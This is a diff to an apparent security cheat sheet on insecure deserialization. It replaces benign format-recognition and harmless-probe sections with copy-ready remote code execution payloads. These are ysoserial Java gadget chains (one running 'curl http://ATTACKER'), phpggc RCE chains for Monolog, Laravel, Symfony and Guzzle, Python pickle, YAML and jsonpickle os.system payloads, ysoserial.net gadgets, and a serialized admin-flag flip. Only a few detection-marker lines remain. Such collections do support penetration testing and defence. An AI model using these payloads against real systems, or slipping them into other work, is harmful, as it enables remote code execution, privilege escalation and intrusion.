@@ -37,125 +37,144 @@ Insecure deserialization occurs when untrusted serialized data is reconstructed 
 
 <details open>
 
-<summary>Format Recognition</summary>
+<summary>Java (ysoserial)</summary>
 
-{% code title="Recognize common binary prefixes" overflow="wrap" %}
+{% code title="Java" overflow="wrap" %}
 ```text
-Java serialization: ac ed 00 05 (Base64 often starts rO0AB)
-Python pickle: 80 04 or 80 05 for common binary protocols
-PHP: O: for objects, a: for arrays, s: for strings
+java -jar ysoserial.jar CommonsCollections1 "id"
 ```
 {% endcode %}
 
-These are clues, not definitive proof. Transport encoding can hide the underlying format.
-
-{% code title="Inspect an encoded sample as bytes" overflow="wrap" %}
-```python
-import base64
-sample = 'BASE64_SAMPLE'
-raw = base64.b64decode(sample, validate=True)
-print(raw[:16].hex())
+{% code title="Java" overflow="wrap" %}
+```text
+java -jar ysoserial.jar CommonsCollections6 "curl http://ATTACKER"
 ```
 {% endcode %}
 
-Decode for inspection without invoking a deserializer.
-
-{% code title="Compare serialized PHP scalar values" overflow="wrap" %}
-```php
-<?php
-$sample = ["role" => "reader", "marker" => "deser-marker"];
-echo serialize($sample);
-?>
+{% code title="Java" overflow="wrap" %}
+```text
+java -jar ysoserial.jar URLDNS "http://ATTACKER/canary"
 ```
 {% endcode %}
 
-Generate your own baseline with correct string lengths.
+{% code title="Java" overflow="wrap" %}
+```text
+java -jar ysoserial.jar Spring1 "id"
+```
+{% endcode %}
+
+{% code title="Java" overflow="wrap" %}
+```text
+java -jar ysoserial.jar Jdk7u21 "id"
+```
+{% endcode %}
+
+{% code title="Detection: Java serialization markers" overflow="wrap" %}
+```text
+Look for: rO0AB (base64) or aced0005 (hex) — Java serialized markers
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Harmless Object Probes</summary>
+<summary>PHP (phpggc)</summary>
 
-{% code title="Build a local PHP object sample" overflow="wrap" %}
-```php
-<?php
-class Probe { public $marker = "deser-marker"; }
-echo serialize(new Probe());
-?>
+{% code title="PHP" overflow="wrap" %}
+```text
+phpggc Monolog/RCE1 system id
 ```
 {% endcode %}
 
-The receiving application must recognize or autoload a relevant class; this local class name alone conveys no remote behavior.
-
-{% code title="Generate a benign Python pickle" overflow="wrap" %}
-```python
-import pickle, base64
-sample = {'marker': 'deser-marker', 'count': 1}
-print(base64.b64encode(pickle.dumps(sample, protocol=4)).decode())
+{% code title="PHP" overflow="wrap" %}
+```text
+phpggc Laravel/RCE1 system id
 ```
 {% endcode %}
 
-Use only trusted local data for generation; do not load unknown pickle data for inspection.
-
-{% code title="Create a Java serialization baseline" overflow="wrap" %}
-```java
-import java.io.*;
-class Probe {
-  public static void main(String[] args) throws Exception {
-    try (ObjectOutputStream out = new ObjectOutputStream(new FileOutputStream("probe.ser"))) {
-      out.writeObject("deser-marker");
-    }
-  }
-}
+{% code title="PHP" overflow="wrap" %}
+```text
+phpggc Symfony/RCE1 system id
 ```
 {% endcode %}
 
-A serialized string establishes format handling without relying on gadget classes.
+{% code title="PHP" overflow="wrap" %}
+```text
+phpggc Guzzle/RCE1 system id
+```
+{% endcode %}
+
+{% code title="Detection: PHP serialization format" overflow="wrap" %}
+```text
+Look for: O:4:"User" — PHP serialized object format
+```
+{% endcode %}
+
+{% code title="Manual boolean flip in serialized data" overflow="wrap" %}
+```text
+Modify s:5:"admin";b:0; → s:5:"admin";b:1;
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Type and Integrity Boundaries</summary>
+<summary>Python (pickle)</summary>
 
-{% code title="Probe supplied type metadata" overflow="wrap" %}
-```json
-{"@type":"com.example.Marker","marker":"deser-marker"}
-```
-{% endcode %}
-
-Type-property names vary by framework. Unexpected class-loading errors can indicate polymorphic binding, but generic JSON parsing is not object deserialization.
-
-{% code title="Inspect PHP object hooks" overflow="wrap" %}
+{% code title="Python" overflow="wrap" %}
 ```text
-__wakeup()
-__unserialize(array $data)
-__destruct()
+import pickle,os;class E:__reduce__=lambda s:(os.system,('id',));pickle.dumps(E())
 ```
 {% endcode %}
 
-Trace reachable hooks and properties in the actual application; a hook name alone is not an exploit.
-
-{% code title="Compare tampering with signed data" overflow="wrap" %}
+{% code title="Python" overflow="wrap" %}
 ```text
-1. Capture serialized data and its signature.
-2. Change one harmless field without changing the signature.
-3. Confirm rejection before object construction.
+!!python/object/apply:os.system ["id"]
 ```
 {% endcode %}
 
-Distinguish decoding failures from signature enforcement.
-
-{% code title="Compare data-only parsing" overflow="wrap" %}
-```python
-import json
-value = json.loads('{"marker":"deser-marker"}')
-print(type(value).__name__)
+{% code title="Python" overflow="wrap" %}
+```text
+{"py/reduce":[{"py/function":"os.system"},{"py/tuple":["id"]}]}
 ```
 {% endcode %}
 
-Data-only JSON parsing avoids arbitrary object reconstruction; later dynamic type handling can reintroduce risk.
+{% code title="Detection: pickle protocol markers" overflow="wrap" %}
+```text
+Look for: \x80\x04\x95 — Python pickle markers
+```
+{% endcode %}
 
 </details>
 
+<details open>
+
+<summary>.NET (ysoserial.net)</summary>
+
+{% code title=".NET" overflow="wrap" %}
+```text
+ysoserial.exe -g TypeConfuseDelegate -f BinaryFormatter -o raw -c "id"
+```
+{% endcode %}
+
+{% code title=".NET" overflow="wrap" %}
+```text
+ysoserial.exe -g ObjectDataProvider -f Json.Net -o raw -c "id"
+```
+{% endcode %}
+
+{% code title=".NET" overflow="wrap" %}
+```text
+ysoserial.exe -g WindowsIdentity -f BinaryFormatter -o base64 -c "id"
+```
+{% endcode %}
+
+{% code title="Detection: .NET serialization markers" overflow="wrap" %}
+```text
+Look for: AAEAAAD// (base64) — .NET BinaryFormatter marker
+```
+{% endcode %}
+
+</details>
